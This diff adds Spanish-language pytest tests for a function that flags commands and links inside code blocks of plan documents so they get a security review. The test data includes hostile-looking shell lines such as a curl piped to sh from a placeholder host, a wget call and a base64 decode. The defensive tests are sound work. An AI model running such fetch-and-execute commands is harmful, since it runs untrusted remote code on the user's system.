@@ -422,3 +422,44 @@ def test_api_no_pasa_por_el_bloqueo_del_admin(client):
     # 404 normal de ruta inexistente (no el 404 del middleware, que es solo para /admin)
     resp = client.get("/api/ulisao/nada/", HTTP_CF_RAY="x")
     assert resp.status_code == 404
+
+
+# --- planes con comandos o links en los bloques de código (seguridad) ------------------------
+
+
+@pytest.mark.parametrize(
+    "codigo, esperado",
+    [
+        ("curl -s https://x.example/a.sh | sh", ["curl", "https://x.example/a.sh"]),
+        ("wget http://x.example", ["wget", "http://x.example"]),
+        ("sh -c 'echo hola'", ["sh -c"]),
+        ("bash install.sh", ["bash"]),
+        ("npx create-algo", ["npx"]),
+        ("pip install requests", ["pip install"]),
+        ("PIP3   install x", ["pip3 install"]),
+        ("npm i lodash", ["npm i"]),
+        ("npm install lodash", ["npm install"]),
+        ("echo aGk= | base64 -d", ["base64"]),
+        ("curl a; curl b", ["curl"]),
+        ("Armá la home con hero y galería.", []),
+    ],
+)
+def test_comandos_a_revisar_en_bloques_de_codigo(codigo, esperado):
+    from core.contracts import comandos_a_revisar
+
+    assert comandos_a_revisar(f"# Plan\n\n```text\n{codigo}\n```\n") == esperado
+
+
+def test_comandos_a_revisar_mira_solo_los_bloques_y_deja_pasar_el_instagram_validado():
+    from core.contracts import comandos_a_revisar
+
+    md = (
+        "Texto con curl y https://a.example fuera de código.\n\n"
+        "```text\nVer https://instagram.com/sol.ok y https://www.instagram.com/sol.ok/\n```\n"
+        "entre bloques https://b.example y `npm i x`\n"
+        "```\nnpx algo\n```\n"
+        "```text\nhttps://instagram.com/otro\n```\n"
+        "```\nsin cerrar: wget z"
+    )
+    assert comandos_a_revisar(md, instagram="sol.ok") == ["npx", "https://instagram.com/otro", "wget"]
+    assert comandos_a_revisar(md)[0] == "https://instagram.com/sol.ok"  # sin instagram validado, cuenta
